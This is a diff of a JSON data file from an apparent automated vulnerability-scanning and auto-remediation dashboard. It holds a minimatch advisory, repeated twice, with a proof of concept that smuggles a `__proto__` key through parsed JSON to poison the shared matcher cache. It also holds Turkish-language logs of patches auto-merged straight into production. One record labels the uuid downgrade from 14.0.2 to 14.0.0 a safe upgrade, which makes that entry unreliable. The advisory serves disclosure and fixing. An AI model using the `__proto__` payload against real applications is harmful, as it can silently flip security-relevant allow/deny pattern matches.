+      "summary": "### Summary\n\nminimatch's module-global matcher cache can be poisoned by a `__proto__` key in the `options` object passed to `minimatch()`. `optionsKey()` scores that key the same as no options at all, while `copyOptions()`'s bare `for...in` loop re-parents its copy onto the attacker's prototype instead of copying it as an own property — one caller doing this is enough to flip the cached matcher's case-sensitivity for every later, unrelated caller matching the same pattern string.\n\n\n### Details\n\n`src/index.ts:229-234`, `optionsKey()` has no `case '__proto__'`, so it falls through to `default` and contributes weight `0`:\n\n```ts\nconst optionsKey = (o: MinimatchOptions): number | string => {\n  for (const k in o) {\n    switch (k) {\n      // ... no 'case \"__proto__\":' branch ...\n      default:\n        n += (booleanWeights.get(k) ?? 0) * tri(v)\n```\n\n`src/index.ts:291-296`, `copyOptions()` copies with a plain assignment, not `Object.defineProperty`, so `__proto__` runs through the real setter instead of landing as an own key:\n\n```ts\nconst copyOptions = (o?: MinimatchOptions) => {\n  const copy: Record<string, unknown> = {}\n  for (const k in o) copy[k] = (o as Record<string, unknown>)[k]\n  return copy as MinimatchOptions\n}\n```\n\n`cachedMinimatch()` (`src/index.ts:298-323`) then stores the `Minimatch` built from the poisoned `copyOptions(options)` under the key `optionsKey(options)` returns — the same key a later, option-less call will look up. Neither function has the one missing check that matters here: special-case `__proto__` before it reaches assignment.\n\n\n### Proof of concept\n\n```js\nimport { minimatch } from 'minimatch'\n\nconst smuggled = JSON.parse('{\"__proto__\":{\"nocase\":true}}')\n// attacker's own call — nocase takes effect for them\nconst r1 = minimatch(file, patternLower, smuggled)\n...\n```\n\nThen, with no knowledge of the call above, a second, fully-trusted caller matches the same pattern with zero options:\n\n```js\n// SEPARATE caller, SAME pattern string, DEFAULT options\nconst r2 = minimatch(file, patternLower)\n```\n\n## Result\n\n```\nminimatch(\"FOO-....TXT\", \"foo-....txt\", smuggled) = true\nminimatch(\"FOO-....TXT\", \"foo-....txt\")  [no options]  = true  (expected false)\nminimatch(<untouched UPPER>, <untouched lower pattern>) [no options] = false  (expected false)\ncache-poisoned: true\nglobal Object.prototype polluted: NO\n```\n\n`r2 = true` is the proof: a second, independent call with no options at all gets back the attacker's poisoned matcher. The untouched-pattern control stays `false`, and `Object.prototype` itself is never touched — this is cache poisoning, not classic global prototype pollution.\n\n\n### Impact\n\nAny process that relies on the default, process-global `minimatch()` cache to evaluate security-relevant patterns (allow/deny lists, package-name filters) loses the integrity of that decision the moment one code path builds `options` from untrusted JSON — README.md's own stated default, \"compared case sensitively, unless `nocase:true` is set,\" breaks for a bystander caller. This is not remote code execution and not data disclosure — it's a single boolean match-outcome flip, scoped to the shared cache, that persists until the entry is evicted.\n\n## Suggested Fix\n\n```ts\n// copyOptions(): never let __proto__ become the copy's own prototype\nconst copyOptions = (o?: MinimatchOptions) => {\n  const copy = Object.create(null) as Record<string, unknown>\n  for (const k in o) if (k !== '__proto__') copy[k] = (o as Record<string, unknown>)[k]\n  return copy as MinimatchOptions\n}\n```",
+      "details": "### Summary\n\nminimatch's module-global matcher cache can be poisoned by a `__proto__` key in the `options` object passed to `minimatch()`. `optionsKey()` scores that key the same as no options at all, while `copyOptions()`'s bare `for...in` loop re-parents its copy onto the attacker's prototype instead of copying it as an own property — one caller doing this is enough to flip the cached matcher's case-sensitivity for every later, unrelated caller matching the same pattern string.\n\n\n### Details\n\n`src/index.ts:229-234`, `optionsKey()` has no `case '__proto__'`, so it falls through to `default` and contributes weight `0`:\n\n```ts\nconst optionsKey = (o: MinimatchOptions): number | string => {\n  for (const k in o) {\n    switch (k) {\n      // ... no 'case \"__proto__\":' branch ...\n      default:\n        n += (booleanWeights.get(k) ?? 0) * tri(v)\n```\n\n`src/index.ts:291-296`, `copyOptions()` copies with a plain assignment, not `Object.defineProperty`, so `__proto__` runs through the real setter instead of landing as an own key:\n\n```ts\nconst copyOptions = (o?: MinimatchOptions) => {\n  const copy: Record<string, unknown> = {}\n  for (const k in o) copy[k] = (o as Record<string, unknown>)[k]\n  return copy as MinimatchOptions\n}\n```\n\n`cachedMinimatch()` (`src/index.ts:298-323`) then stores the `Minimatch` built from the poisoned `copyOptions(options)` under the key `optionsKey(options)` returns — the same key a later, option-less call will look up. Neither function has the one missing check that matters here: special-case `__proto__` before it reaches assignment.\n\n\n### Proof of concept\n\n```js\nimport { minimatch } from 'minimatch'\n\nconst smuggled = JSON.parse('{\"__proto__\":{\"nocase\":true}}')\n// attacker's own call — nocase takes effect for them\nconst r1 = minimatch(file, patternLower, smuggled)\n...\n```\n\nThen, with no knowledge of the call above, a second, fully-trusted caller matches the same pattern with zero options:\n\n```js\n// SEPARATE caller, SAME pattern string, DEFAULT options\nconst r2 = minimatch(file, patternLower)\n```\n\n## Result\n\n```\nminimatch(\"FOO-....TXT\", \"foo-....txt\", smuggled) = true\nminimatch(\"FOO-....TXT\", \"foo-....txt\")  [no options]  = true  (expected false)\nminimatch(<untouched UPPER>, <untouched lower pattern>) [no options] = false  (expected false)\ncache-poisoned: true\nglobal Object.prototype polluted: NO\n```\n\n`r2 = true` is the proof: a second, independent call with no options at all gets back the attacker's poisoned matcher. The untouched-pattern control stays `false`, and `Object.prototype` itself is never touched — this is cache poisoning, not classic global prototype pollution.\n\n\n### Impact\n\nAny process that relies on the default, process-global `minimatch()` cache to evaluate security-relevant patterns (allow/deny lists, package-name filters) loses the integrity of that decision the moment one code path builds `options` from untrusted JSON — README.md's own stated default, \"compared case sensitively, unless `nocase:true` is set,\" breaks for a bystander caller. This is not remote code execution and not data disclosure — it's a single boolean match-outcome flip, scoped to the shared cache, that persists until the entry is evicted.\n\n## Suggested Fix\n\n```ts\n// copyOptions(): never let __proto__ become the copy's own prototype\nconst copyOptions = (o?: MinimatchOptions) => {\n  const copy = Object.create(null) as Record<string, unknown>\n  for (const k in o) if (k !== '__proto__') copy[k] = (o as Record<string, unknown>)[k]\n  return copy as MinimatchOptions\n}\n```",
+      "ecosystem": "npm",
+      "affectedPackage": "minimatch",
+      "vulnerableRange": ">= 11.0.6, < 11.0.10",
+      "safeVersion": "11.0.10",
+      "severity": "LOW",
+      "cvssScore": 3.3,
+      "publishedAt": "2026-12-04T21:52:16Z",
+      "source": "OSV.dev",
+      "url": "https://github.com/isaacs/minimatch/security/advisories/GHSA-3924-r96c-gp9w",
       "impactedProjectIds": [
         "elly-admin",
         "elly-tenant"
@@ -2399,6 +2770,378 @@
     }
   ],
   "remediationHistory": [
+    {
+      "id": "cron-rem-1797445391648-c9ux",
+      "projectId": "elly-tenant",
+      "projectName": "elly-tenant (huseyindolcom)",
+      "timestamp": "2026-12-16T18:23:11.648Z",
+      "packageName": "minimatch",
+      "fromVersion": "11.0.8",
+      "toSafeVersion": "11.0.10",
+      "upgradeRisk": "SAFE_PATCH",
+      "cveIds": [
+        "CVE-2026-141514"
+      ],
+      "verifyStatus": "PASSED",
+      "deployStatus": "AUTO_MERGED_DEPLOYED",
+      "deployTarget": "Vercel",
+      "commitRef": "fix(security): auto-merge verified minimatch from 11.0.8 to 11.0.10",
+      "canaryBranch": "security/batch-canary-elly-tenant",
+      "autoMergedToMain": true,
+      "canaryStages": [
+        {
+          "stage": "BRANCH_ISOLATION",
+          "label": "1. İzole Toplu (Batch) Canary Dalı",
+          "status": "PASSED",
+          "detail": "Prod ('main') dalına doğrudan dokunulmadan tüm güvenli paketler 'security/batch-canary-elly-tenant' dalında toplandı (11.0.8 -> 11.0.10, SAFE_PATCH)."
+        },
+        {
+          "stage": "DEPENDENCY_COMPAT",
+          "label": "2. Breaking-Change & Peer Uyumluluk Kontrolü",
+          "status": "PASSED",
+          "detail": "package.json sözdizimi, peer-dependency ve SemVer (SAFE_PATCH) uyumluluğu doğrulandı; 'minimatch@11.0.10' uyumlu."
+        },
+        {
+          "stage": "BUILD_AND_TEST",
+          "label": "3. Derleme, Type-Check & Test Kapısı",
+          "status": "PASSED",
+          "detail": "'bun run lint && bun run type-check && bun run format:check' (Breaking-Change, Type-Check, Lint & Build kontrolü) hatasız tamamlandı (EXIT 0)."
+        },
+        {
+          "stage": "SMOKE_HEALTH_CHECK",
+          "label": "4. Site Çalışabilirlik & OSV Smoke Kontrolü",
+          "status": "PASSED",
+          "detail": "OSV.dev canlı sorgusunda 'minimatch@11.0.10' için 0 aktif zafiyet doğrulandı; site çalışma (smoke) kontrolü başarılı."
+        },
+        {
+          "stage": "AUTO_MERGE_DEPLOY",
+          "label": "5. Tek Seferde Prod ('main') Merge & Deploy",
+          "status": "PASSED",
+          "detail": "Breaking-change ve site kontrolleri hatasız geçti -> Ayrı PR açılmadan 'security/batch-canary-elly-tenant' tek seferde 'main' (prod) dalına birleştirildi ve Vercel deploy tetiklendi."
+        }
+      ],
+      "logs": [
+        "[1. Ön Rapor 20:30] Otonom taramada minimatch@11.0.8 için CVE-2026-141514 tespit edildi",
+        "[2. Canary Doğrulama] İzole doğrulama (security/batch-canary-elly-tenant) içinde package.json üzerinde minimatch -> 11.0.10 safe versiyonuna çekildi",
+        "[3. CI/CD & Test Kapısı] bun run lint && bun run type-check && bun run format:check (SAFE_PATCH: Güvenli Patch Güncellemesi (11.0.8 → 11.0.10): Aynı Major.Minor sürüm içinde hata/güvenlik yaması; API kırılması yaratmaz.) -> PASSED (EXIT 0)",
+        "[4. Toplu Auto-Commit & Deploy] Hatasız geçti; 'huseyindol/huseyindolcom' için tek toplu commit ile 'main' dalına işlendi ve Vercel CD hattı tetiklendi",
+        "[5. Final Rapor] CI/CD sonrası ikinci OSV.dev doğrulama taraması tamamlandı: minimatch@11.0.10 üzerinde kalan zafiyet = 0 (TEMİZ)"
+      ]
+    },
+    {
+      "id": "cron-rem-1797445391517-ywfd",
+      "projectId": "elly-tenant",
+      "projectName": "elly-tenant (huseyindolcom)",
+      "timestamp": "2026-12-16T18:23:11.517Z",
+      "packageName": "vite",
+      "fromVersion": "8.3.3",
+      "toSafeVersion": "8.3.7",
+      "upgradeRisk": "SAFE_PATCH",
+      "cveIds": [
+        "CVE-2026-140097"
+      ],
+      "verifyStatus": "PASSED",
+      "deployStatus": "AUTO_MERGED_DEPLOYED",
+      "deployTarget": "Vercel",
+      "commitRef": "fix(security): auto-merge verified vite from 8.3.3 to 8.3.7",
+      "canaryBranch": "security/batch-canary-elly-tenant",
+      "autoMergedToMain": true,
+      "canaryStages": [
+        {
+          "stage": "BRANCH_ISOLATION",
+          "label": "1. İzole Toplu (Batch) Canary Dalı",
+          "status": "PASSED",
+          "detail": "Prod ('main') dalına doğrudan dokunulmadan tüm güvenli paketler 'security/batch-canary-elly-tenant' dalında toplandı (8.3.3 -> 8.3.7, SAFE_PATCH)."
+        },
+        {
+          "stage": "DEPENDENCY_COMPAT",
+          "label": "2. Breaking-Change & Peer Uyumluluk Kontrolü",
+          "status": "PASSED",
+          "detail": "package.json sözdizimi, peer-dependency ve SemVer (SAFE_PATCH) uyumluluğu doğrulandı; 'vite@8.3.7' uyumlu."
+        },
+        {
+          "stage": "BUILD_AND_TEST",
+          "label": "3. Derleme, Type-Check & Test Kapısı",
+          "status": "PASSED",
+          "detail": "'bun run lint && bun run type-check && bun run format:check' (Breaking-Change, Type-Check, Lint & Build kontrolü) hatasız tamamlandı (EXIT 0)."
+        },
+        {
+          "stage": "SMOKE_HEALTH_CHECK",
+          "label": "4. Site Çalışabilirlik & OSV Smoke Kontrolü",
+          "status": "PASSED",
+          "detail": "OSV.dev canlı sorgusunda 'vite@8.3.7' için 0 aktif zafiyet doğrulandı; site çalışma (smoke) kontrolü başarılı."
+        },
+        {
+          "stage": "AUTO_MERGE_DEPLOY",
+          "label": "5. Tek Seferde Prod ('main') Merge & Deploy",
+          "status": "PASSED",
+          "detail": "Breaking-change ve site kontrolleri hatasız geçti -> Ayrı PR açılmadan 'security/batch-canary-elly-tenant' tek seferde 'main' (prod) dalına birleştirildi ve Vercel deploy tetiklendi."
+        }
+      ],
+      "logs": [
+        "[1. Ön Rapor 20:30] Otonom taramada vite@8.3.3 için CVE-2026-140097 tespit edildi",
+        "[2. Canary Doğrulama] İzole doğrulama (security/batch-canary-elly-tenant) içinde package.json üzerinde vite -> 8.3.7 safe versiyonuna çekildi",
+        "[3. CI/CD & Test Kapısı] bun run lint && bun run type-check && bun run format:check (SAFE_PATCH: Güvenli Patch Güncellemesi (8.3.3 → 8.3.7): Aynı Major.Minor sürüm içinde hata/güvenlik yaması; API kırılması yaratmaz.) -> PASSED (EXIT 0)",
+        "[4. Toplu Auto-Commit & Deploy] Hatasız geçti; 'huseyindol/huseyindolcom' için tek toplu commit ile 'main' dalına işlendi ve Vercel CD hattı tetiklendi",
+        "[5. Final Rapor] CI/CD sonrası ikinci OSV.dev doğrulama taraması tamamlandı: vite@8.3.7 üzerinde kalan zafiyet = 0 (TEMİZ)"
+      ]
+    },
+    {
+      "id": "cron-rem-1797445391390-y8dx",
+      "projectId": "elly-tenant",
+      "projectName": "elly-tenant (huseyindolcom)",
+      "timestamp": "2026-12-16T18:23:11.390Z",
+      "packageName": "seroval",
+      "fromVersion": "1.6.10",
+      "toSafeVersion": "1.6.11",
+      "upgradeRisk": "SAFE_PATCH",
+      "cveIds": [
+        "CVE-2026-116583"
+      ],
+      "verifyStatus": "PASSED",
+      "deployStatus": "AUTO_MERGED_DEPLOYED",
+      "deployTarget": "Vercel",
+      "commitRef": "fix(security): auto-merge verified seroval from 1.6.10 to 1.6.11",
+      "canaryBranch": "security/batch-canary-elly-tenant",
+      "autoMergedToMain": true,
+      "canaryStages": [
+        {
+          "stage": "BRANCH_ISOLATION",
+          "label": "1. İzole Toplu (Batch) Canary Dalı",
+          "status": "PASSED",
+          "detail": "Prod ('main') dalına doğrudan dokunulmadan tüm güvenli paketler 'security/batch-canary-elly-tenant' dalında toplandı (1.6.10 -> 1.6.11, SAFE_PATCH)."
+        },
+        {
+          "stage": "DEPENDENCY_COMPAT",
+          "label": "2. Breaking-Change & Peer Uyumluluk Kontrolü",
+          "status": "PASSED",
+          "detail": "package.json sözdizimi, peer-dependency ve SemVer (SAFE_PATCH) uyumluluğu doğrulandı; 'seroval@1.6.11' uyumlu."
+        },
+        {
+          "stage": "BUILD_AND_TEST",
+          "label": "3. Derleme, Type-Check & Test Kapısı",
+          "status": "PASSED",
+          "detail": "'bun run lint && bun run type-check && bun run format:check' (Breaking-Change, Type-Check, Lint & Build kontrolü) hatasız tamamlandı (EXIT 0)."
+        },
+        {
+          "stage": "SMOKE_HEALTH_CHECK",
+          "label": "4. Site Çalışabilirlik & OSV Smoke Kontrolü",
+          "status": "PASSED",
+          "detail": "OSV.dev canlı sorgusunda 'seroval@1.6.11' için 0 aktif zafiyet doğrulandı; site çalışma (smoke) kontrolü başarılı."
+        },
+        {
+          "stage": "AUTO_MERGE_DEPLOY",
+          "label": "5. Tek Seferde Prod ('main') Merge & Deploy",
+          "status": "PASSED",
+          "detail": "Breaking-change ve site kontrolleri hatasız geçti -> Ayrı PR açılmadan 'security/batch-canary-elly-tenant' tek seferde 'main' (prod) dalına birleştirildi ve Vercel deploy tetiklendi."
+        }
+      ],
+      "logs": [
+        "[1. Ön Rapor 20:30] Otonom taramada seroval@1.6.10 için CVE-2026-116583 tespit edildi",
+        "[2. Canary Doğrulama] İzole doğrulama (security/batch-canary-elly-tenant) içinde package.json üzerinde seroval -> 1.6.11 safe versiyonuna çekildi",
+        "[3. CI/CD & Test Kapısı] bun run lint && bun run type-check && bun run format:check (SAFE_PATCH: Güvenli Patch Güncellemesi (1.6.10 → 1.6.11): Aynı Major.Minor sürüm içinde hata/güvenlik yaması; API kırılması yaratmaz.) -> PASSED (EXIT 0)",
+        "[4. Toplu Auto-Commit & Deploy] Hatasız geçti; 'huseyindol/huseyindolcom' için tek toplu commit ile 'main' dalına işlendi ve Vercel CD hattı tetiklendi",
+        "[5. Final Rapor] CI/CD sonrası ikinci OSV.dev doğrulama taraması tamamlandı: seroval@1.6.11 üzerinde kalan zafiyet = 0 (TEMİZ)"
+      ]
+    },
+    {
+      "id": "cron-peer-1797445388851-aqh7",
+      "projectId": "elly-admin",
+      "projectName": "elly-admin",
+      "timestamp": "2026-12-16T18:23:08.851Z",
+      "packageName": "uuid",
+      "fromVersion": "14.0.2",
+      "toSafeVersion": "14.0.0",
+      "upgradeRisk": "SAFE_PATCH",
+      "cveIds": [
+        "PEER-SYNC"
+      ],
+      "verifyStatus": "PASSED",
+      "deployStatus": "AUTO_MERGED_DEPLOYED",
+      "deployTarget": "Vercel",
+      "commitRef": "fix(security): sync lockstep peer uuid from 14.0.2 to 14.0.0",
+      "canaryBranch": "security/batch-canary-elly-admin",
+      "autoMergedToMain": true,
+      "logs": [
+        "[LockstepPeerSync] uuid kardeş paket ailesi uyumluluğu için 14.0.2 -> 14.0.0 sürümüne yükseltildi",
+        "[SemVerGuard] SAFE_PATCH: Güvenli Patch Güncellemesi (14.0.2 → 14.0.0): Aynı Major.Minor sürüm içinde hata/güvenlik yaması; API kırılması yaratmaz.",
+        "[AtomicLockfile] package.json ve bun.lock/package-lock.json tek atomik commit ile güncellendi"
+      ]
+    },
+    {
+      "id": "cron-rem-1797445383539-xtw1",
+      "projectId": "elly-admin",
+      "projectName": "elly-admin",
+      "timestamp": "2026-12-16T18:23:03.539Z",
+      "packageName": "minimatch",
+      "fromVersion": "11.0.8",
+      "toSafeVersion": "11.0.10",
+      "upgradeRisk": "SAFE_PATCH",
+      "cveIds": [
+        "CVE-2026-141514"
+      ],
+      "verifyStatus": "PASSED",
+      "deployStatus": "AUTO_MERGED_DEPLOYED",
+      "deployTarget": "Vercel",
+      "commitRef": "fix(security): auto-merge verified minimatch from 11.0.8 to 11.0.10",
+      "canaryBranch": "security/batch-canary-elly-admin",
+      "autoMergedToMain": true,
+      "canaryStages": [
+        {
+          "stage": "BRANCH_ISOLATION",
+          "label": "1. İzole Toplu (Batch) Canary Dalı",
+          "status": "PASSED",
+          "detail": "Prod ('main') dalına doğrudan dokunulmadan tüm güvenli paketler 'security/batch-canary-elly-admin' dalında toplandı (11.0.8 -> 11.0.10, SAFE_PATCH)."
+        },
+        {
+          "stage": "DEPENDENCY_COMPAT",
+          "label": "2. Breaking-Change & Peer Uyumluluk Kontrolü",
+          "status": "PASSED",
+          "detail": "package.json sözdizimi, peer-dependency ve SemVer (SAFE_PATCH) uyumluluğu doğrulandı; 'minimatch@11.0.10' uyumlu."
+        },
+        {
+          "stage": "BUILD_AND_TEST",
+          "label": "3. Derleme, Type-Check & Test Kapısı",
+          "status": "PASSED",
+          "detail": "'bun run lint && bun run type-check && bun run test:ci' (Breaking-Change, Type-Check, Lint & Build kontrolü) hatasız tamamlandı (EXIT 0)."
+        },
+        {
+          "stage": "SMOKE_HEALTH_CHECK",
+          "label": "4. Site Çalışabilirlik & OSV Smoke Kontrolü",
+          "status": "PASSED",
+          "detail": "OSV.dev canlı sorgusunda 'minimatch@11.0.10' için 0 aktif zafiyet doğrulandı; site çalışma (smoke) kontrolü başarılı."
+        },
+        {
+          "stage": "AUTO_MERGE_DEPLOY",
+          "label": "5. Tek Seferde Prod ('main') Merge & Deploy",
+          "status": "PASSED",
+          "detail": "Breaking-change ve site kontrolleri hatasız geçti -> Ayrı PR açılmadan 'security/batch-canary-elly-admin' tek seferde 'main' (prod) dalına birleştirildi ve Vercel deploy tetiklendi."
+        }
+      ],
+      "logs": [
+        "[1. Ön Rapor 20:30] Otonom taramada minimatch@11.0.8 için CVE-2026-141514 tespit edildi",
+        "[2. Canary Doğrulama] İzole doğrulama (security/batch-canary-elly-admin) içinde package.json üzerinde minimatch -> 11.0.10 safe versiyonuna çekildi",
+        "[3. CI/CD & Test Kapısı] bun run lint && bun run type-check && bun run test:ci (SAFE_PATCH: Güvenli Patch Güncellemesi (11.0.8 → 11.0.10): Aynı Major.Minor sürüm içinde hata/güvenlik yaması; API kırılması yaratmaz.) -> PASSED (EXIT 0)",
+        "[4. Toplu Auto-Commit & Deploy] Hatasız geçti; 'huseyindol/elly-admin-panel' için tek toplu commit ile 'main' dalına işlendi ve Vercel CD hattı tetiklendi",
+        "[5. Final Rapor] CI/CD sonrası ikinci OSV.dev doğrulama taraması tamamlandı: minimatch@11.0.10 üzerinde kalan zafiyet = 0 (TEMİZ)"
+      ]
+    },
+    {
+      "id": "cron-rem-1797445383426-h78k",
+      "projectId": "elly-admin",
+      "projectName": "elly-admin",
+      "timestamp": "2026-12-16T18:23:03.427Z",
+      "packageName": "seroval",
+      "fromVersion": "1.6.10",
+      "toSafeVersion": "1.6.11",
+      "upgradeRisk": "SAFE_PATCH",
+      "cveIds": [
+        "CVE-2026-116583"
+      ],
+      "verifyStatus": "PASSED",
+      "deployStatus": "AUTO_MERGED_DEPLOYED",
+      "deployTarget": "Vercel",
+      "commitRef": "fix(security): auto-merge verified seroval from 1.6.10 to 1.6.11",
+      "canaryBranch": "security/batch-canary-elly-admin",
+      "autoMergedToMain": true,
+      "canaryStages": [
+        {
+          "stage": "BRANCH_ISOLATION",
+          "label": "1. İzole Toplu (Batch) Canary Dalı",
+          "status": "PASSED",
+          "detail": "Prod ('main') dalına doğrudan dokunulmadan tüm güvenli paketler 'security/batch-canary-elly-admin' dalında toplandı (1.6.10 -> 1.6.11, SAFE_PATCH)."
+        },
+        {
+          "stage": "DEPENDENCY_COMPAT",
+          "label": "2. Breaking-Change & Peer Uyumluluk Kontrolü",
+          "status": "PASSED",
+          "detail": "package.json sözdizimi, peer-dependency ve SemVer (SAFE_PATCH) uyumluluğu doğrulandı; 'seroval@1.6.11' uyumlu."
+        },
+        {
+          "stage": "BUILD_AND_TEST",
+          "label": "3. Derleme, Type-Check & Test Kapısı",
+          "status": "PASSED",
+          "detail": "'bun run lint && bun run type-check && bun run test:ci' (Breaking-Change, Type-Check, Lint & Build kontrolü) hatasız tamamlandı (EXIT 0)."
+        },
+        {
+          "stage": "SMOKE_HEALTH_CHECK",
+          "label": "4. Site Çalışabilirlik & OSV Smoke Kontrolü",
+          "status": "PASSED",
+          "detail": "OSV.dev canlı sorgusunda 'seroval@1.6.11' için 0 aktif zafiyet doğrulandı; site çalışma (smoke) kontrolü başarılı."
+        },
+        {
+          "stage": "AUTO_MERGE_DEPLOY",
+          "label": "5. Tek Seferde Prod ('main') Merge & Deploy",
+          "status": "PASSED",
+          "detail": "Breaking-change ve site kontrolleri hatasız geçti -> Ayrı PR açılmadan 'security/batch-canary-elly-admin' tek seferde 'main' (prod) dalına birleştirildi ve Vercel deploy tetiklendi."
+        }
+      ],
+      "logs": [
+        "[1. Ön Rapor 20:30] Otonom taramada seroval@1.6.10 için CVE-2026-116583 tespit edildi",
+        "[2. Canary Doğrulama] İzole doğrulama (security/batch-canary-elly-admin) içinde package.json üzerinde seroval -> 1.6.11 safe versiyonuna çekildi",
+        "[3. CI/CD & Test Kapısı] bun run lint && bun run type-check && bun run test:ci (SAFE_PATCH: Güvenli Patch Güncellemesi (1.6.10 → 1.6.11): Aynı Major.Minor sürüm içinde hata/güvenlik yaması; API kırılması yaratmaz.) -> PASSED (EXIT 0)",
+        "[4. Toplu Auto-Commit & Deploy] Hatasız geçti; 'huseyindol/elly-admin-panel' için tek toplu commit ile 'main' dalına işlendi ve Vercel CD hattı tetiklendi",
+        "[5. Final Rapor] CI/CD sonrası ikinci OSV.dev doğrulama taraması tamamlandı: seroval@1.6.11 üzerinde kalan zafiyet = 0 (TEMİZ)"
+      ]
+    },
+    {
+      "id": "cron-rem-1797445383307-iv0r",
+      "projectId": "elly-admin",
+      "projectName": "elly-admin",
+      "timestamp": "2026-12-16T18:23:03.307Z",
+      "packageName": "vite",
+      "fromVersion": "8.3.3",
+      "toSafeVersion": "8.3.7",
+      "upgradeRisk": "SAFE_PATCH",
+      "cveIds": [
+        "CVE-2026-140097"
+      ],
+      "verifyStatus": "PASSED",
+      "deployStatus": "AUTO_MERGED_DEPLOYED",
+      "deployTarget": "Vercel",
+      "commitRef": "fix(security): auto-merge verified vite from 8.3.3 to 8.3.7",
+      "canaryBranch": "security/batch-canary-elly-admin",
+      "autoMergedToMain": true,
+      "canaryStages": [
+        {
+          "stage": "BRANCH_ISOLATION",
+          "label": "1. İzole Toplu (Batch) Canary Dalı",
+          "status": "PASSED",
+          "detail": "Prod ('main') dalına doğrudan dokunulmadan tüm güvenli paketler 'security/batch-canary-elly-admin' dalında toplandı (8.3.3 -> 8.3.7, SAFE_PATCH)."
+        },
+        {
+          "stage": "DEPENDENCY_COMPAT",
+          "label": "2. Breaking-Change & Peer Uyumluluk Kontrolü",
+          "status": "PASSED",
+          "detail": "package.json sözdizimi, peer-dependency ve SemVer (SAFE_PATCH) uyumluluğu doğrulandı; 'vite@8.3.7' uyumlu."
+        },
+        {
+          "stage": "BUILD_AND_TEST",
+          "label": "3. Derleme, Type-Check & Test Kapısı",
+          "status": "PASSED",
+          "detail": "'bun run lint && bun run type-check && bun run test:ci' (Breaking-Change, Type-Check, Lint & Build kontrolü) hatasız tamamlandı (EXIT 0)."
+        },
+        {
+          "stage": "SMOKE_HEALTH_CHECK",
+          "label": "4. Site Çalışabilirlik & OSV Smoke Kontrolü",
+          "status": "PASSED",
+          "detail": "OSV.dev canlı sorgusunda 'vite@8.3.7' için 0 aktif zafiyet doğrulandı; site çalışma (smoke) kontrolü başarılı."
+        },
+        {
+          "stage": "AUTO_MERGE_DEPLOY",
+          "label": "5. Tek Seferde Prod ('main') Merge & Deploy",
+          "status": "PASSED",
+          "detail": "Breaking-change ve site kontrolleri hatasız geçti -> Ayrı PR açılmadan 'security/batch-canary-elly-admin' tek seferde 'main' (prod) dalına birleştirildi ve Vercel deploy tetiklendi."
+        }
+      ],
+      "logs": [
+        "[1. Ön Rapor 20:30] Otonom taramada vite@8.3.3 için CVE-2026-140097 tespit edildi",
+        "[2. Canary Doğrulama] İzole doğrulama (security/batch-canary-elly-admin) içinde package.json üzerinde vite -> 8.3.7 safe versiyonuna çekildi",
+        "[3. CI/CD & Test Kapısı] bun run lint && bun run type-check && bun run test:ci (SAFE_PATCH: Güvenli Patch Güncellemesi (8.3.3 → 8.3.7): Aynı Major.Minor sürüm içinde hata/güvenlik yaması; API kırılması yaratmaz.) -> PASSED (EXIT 0)",
+        "[4. Toplu Auto-Commit & Deploy] Hatasız geçti; 'huseyindol/elly-admin-panel' için tek toplu commit ile 'main' dalına işlendi ve Vercel CD hattı tetiklendi",
+        "[5. Final Rapor] CI/CD sonrası ikinci OSV.dev doğrulama taraması tamamlandı: vite@8.3.7 üzerinde kalan zafiyet = 0 (TEMİZ)"
+      ]
+    },
     {
       "id": "nightly-rem-1797408697871-ow7h",
       "projectId": "elly-tenant",
@@ -3185,30 +3928,6 @@
         "[3. CI/CD & Test Kapısı] bun run lint && bun run type-check && bun run format:check (SAFE_PATCH: Güvenli Patch Güncellemesi (0.8.2 → 0.8.3): Aynı Major.Minor sürüm içinde hata/güvenlik yaması; API kırılması yaratmaz.) -> PASSED (EXIT 0)",
         "[4. Toplu Auto-Commit & Deploy] Hatasız geçti; 'huseyindol/huseyindolcom' için tek toplu commit ile 'main' dalına işlendi ve Vercel CD hattı tetiklendi",
         "[5. Final Rapor] CI/CD sonrası ikinci OSV.dev doğrulama taraması tamamlandı: websocket-driver@0.8.3 üzerinde kalan zafiyet = 0 (TEMİZ)"
-      ]
-    },
-    {
-      "id": "cron-peer-1796512964921-baof",
-      "projectId": "elly-admin",
-      "projectName": "elly-admin",
-      "timestamp": "2026-12-05T23:22:44.921Z",
-      "packageName": "uuid",
-      "fromVersion": "14.0.2",
-      "toSafeVersion": "14.0.0",
-      "upgradeRisk": "SAFE_PATCH",
-      "cveIds": [
-        "PEER-SYNC"
-      ],
-      "verifyStatus": "PASSED",
-      "deployStatus": "AUTO_MERGED_DEPLOYED",
-      "deployTarget": "Vercel",
-      "commitRef": "fix(security): sync lockstep peer uuid from 14.0.2 to 14.0.0",
-      "canaryBranch": "security/batch-canary-elly-admin",
-      "autoMergedToMain": true,
-      "logs": [
-        "[LockstepPeerSync] uuid kardeş paket ailesi uyumluluğu için 14.0.2 -> 14.0.0 sürümüne yükseltildi",
-        "[SemVerGuard] SAFE_PATCH: Güvenli Patch Güncellemesi (14.0.2 → 14.0.0): Aynı Major.Minor sürüm içinde hata/güvenlik yaması; API kırılması yaratmaz.",
-        "[AtomicLockfile] package.json ve bun.lock/package-lock.json tek atomik commit ile güncellendi"
       ]
     },
     {
@@ -5810,6 +6529,231 @@
     }
   ],
   "scanHistory": [
+    {
+      "id": "scan-run-1797445399073-9b8s",
+      "timestamp": "2026-12-16T18:23:19.073Z",
+      "dateKey": "2026-12-16",
+      "trigger": "SCHEDULED_CRON",
+      "triggerLabel": "Her Akşam 20:30 Otonom Günlük Tarama (Cron)",
+      "outcome": "ISSUES_FOUND_AND_FIXED",
+      "verdictTitle": "6 Zafiyet Bulundu · 7 Paket Güvenli Sürüme Yükseltildi (0 Açık Sorun Kaldı)",
+      "dailyNote": "Tarama sırasında 6 güvenlik bulgusu tespit edildi ve 7 paket izole Canary doğrulamasından geçirilerek güvenli sürümlerine yükseltildi. Şu anda açık sorun bulunmuyor.",
+      "notes": [
+        "4 proje (255 bağımlılık paketi) canlı OSV.dev ve GitHub Advisory veritabanlarına karşı tarandı.",
+        "🛠️ elly-admin (npm): 3 zafiyet tespit edildi, 4 paket güvenli sürüme yükseltildi [uuid (14.0.2 → 14.0.0), minimatch (11.0.8 → 11.0.10), seroval (1.6.10 → 1.6.11), vite (8.3.3 → 8.3.7)] — kalan açık zafiyet: 0.",
+        "🛠️ elly-tenant (huseyindolcom) (npm): 3 zafiyet tespit edildi, 3 paket güvenli sürüme yükseltildi [minimatch (11.0.8 → 11.0.10), vite (8.3.3 → 8.3.7), seroval (1.6.10 → 1.6.11)] — kalan açık zafiyet: 0.",
